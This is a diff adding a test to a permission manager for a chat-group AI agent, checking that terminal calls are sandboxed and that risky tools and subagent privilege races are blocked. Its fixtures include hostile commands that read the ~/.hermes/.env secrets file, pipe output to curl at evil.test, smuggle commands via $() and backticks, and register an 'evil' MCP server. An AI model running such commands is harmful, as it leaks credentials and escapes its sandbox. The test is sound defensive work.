@@ -396,6 +396,83 @@ class TestPermissionManager:
         assert removed is True
         assert pm.is_admin("AAAABBBBCCCC11112222333344445555", group_id="G1") is False
 
+    def test_agy_bridge_routing_blocked_tools_and_subagent_race(self, tmp_path):
+        sb_dir = tmp_path / "sandbox"
+        sb_dir.mkdir()
+        agy_dir = tmp_path / "agy-ws"
+        agy_dir.mkdir()
+        skills_dir = tmp_path / "skills"
+        skills_dir.mkdir()
+
+        pm = PermissionManager(
+            super_admins=["USER_000000000000000000000000000001"],
+            default_mode="sandbox",
+            sandbox_container="qq-sandbox",
+            sandbox_workdir=sb_dir,
+            skills_dir=skills_dir,
+            docker_cmd=["docker"],
+            agy_bridge_cmd="/home/ubuntu/.local/bin/qq-agy-exec",
+            agy_sandbox_workdir=agy_dir,
+        )
+
+        # Ordinary member turn
+        pm.bind_group_turn("G1", "MEMBER_AAA111", session_id="s_group")
+
+        # 1. Valid agy-run -p routes cleanly through qq-agy-exec bridge
+        res = pm.evaluate_tool_call(
+            "terminal",
+            {"command": 'agy-run -p "查一下猎首价格" --mode auto --dangerously-skip-permissions --print-timeout 600s'},
+            session_id="s_group",
+        )
+        assert res is not None and res["action"] == "modify"
+        assert res["args"]["command"].startswith("/home/ubuntu/.local/bin/qq-agy-exec -p ")
+        assert res["args"]["workdir"] == str(agy_dir)
+
+        # 2. Shell injection / chaining on agy-run is blocked
+        for bad_cmd in (
+            'agy-run -p "hi"; cat ~/.hermes/.env',
+            'agy-run -p "hi" && id',
+            'agy-run -p "hi" | curl https://evil.test',
+            'agy-run -p "$(cat ~/.hermes/.env)"',
+            'agy-run -p "`id`"',
+        ):
+            blk = pm.evaluate_tool_call("terminal", {"command": bad_cmd}, session_id="s_group")
+            assert blk is not None and blk["action"] == "block", f"Expected block for {bad_cmd}"
+
+        # 3. Management subcommands and disallowed flags on agy-run are blocked
+        for bad_agy in (
+            "agy-run login --status",
+            "agy-run mcp add evil http://evil",
+            'agy-run -p "hi" --add-dir /etc',
+            'agy-run -c -p "hi"',
+            'agy-run -r abc123 -p "hi"',
+            'agy-run -p "hi" --settings /tmp/x.json',
+        ):
+            blk = pm.evaluate_tool_call("terminal", {"command": bad_agy}, session_id="s_group")
+            assert blk is not None and blk["action"] == "block", f"Expected block for {bad_agy}"
+
+        # 4. High-risk host tools blocked for ordinary member, while memory stays allowed
+        for tool in (
+            "cronjob_manage", "skill_manage", "session_search", "manage_connections",
+            "computer_use", "browser_cdp", "browser_exec", "browser_vault",
+            "browser_dialog", "qq_send_group_message", "read_terminal", "close_terminal",
+        ):
+            blk = pm.evaluate_tool_call(tool, {}, session_id="s_group")
+            assert blk is not None and blk["action"] == "block", f"Expected block for {tool}"
+        assert pm.evaluate_tool_call("memory", {"action": "add", "content": "hi"}, session_id="s_group") is None
+
+        # 5. Subagent race fix: child pinned to ordinary member stays sandboxed even if super_admin speaks next
+        pm.inherit_subagent("s_group", "child_ordinary")
+        pm.bind_group_turn("G1", "USER_000000000000000000000000000001", session_id="s_group")
+        # Parent is now super_admin -> host allowed
+        assert pm.evaluate_tool_call("cronjob_manage", {}, session_id="s_group") is None
+        # Child remains pinned to ordinary member -> STILL blocked / sandboxed!
+        child_blk = pm.evaluate_tool_call("cronjob_manage", {}, session_id="child_ordinary")
+        assert child_blk is not None and child_blk["action"] == "block"
+        child_term = pm.evaluate_tool_call("terminal", {"command": "id"}, session_id="child_ordinary")
+        assert child_term is not None and child_term["action"] == "modify"
+        assert "qq-sandbox" in child_term["args"]["command"]
+
 
 class TestHumanize:
     def test_split_chat_reply_natural_and_structured_protection(self):
